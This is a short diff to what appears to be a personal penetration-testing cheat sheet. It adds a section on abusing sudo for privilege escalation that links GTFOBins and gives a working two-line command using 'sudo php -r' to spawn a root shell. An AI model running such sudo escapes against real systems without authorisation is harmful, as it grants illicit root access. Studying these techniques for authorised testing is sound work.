@@ -29,6 +29,15 @@ _**## SCANNING NETWORK:**_
 # SMB
 * MAN smbclient: https://www.samba.org/samba/docs/current/man-html/smbclient.1.html
 
+# PRIVILEGE ESCALATION: Abusing Sudo
+
+* Interesting link about this: https://gtfobins.github.io/
+
+* If the binary is allowed to run as superuser by sudo, it does not drop the elevated privileges and may be used to access the file system, escalate or maintain privileged access.
+
+`CMD="/bin/sh"`
+`sudo php -r "system('$CMD');"`
+
 
 # Upgrading TTY
 
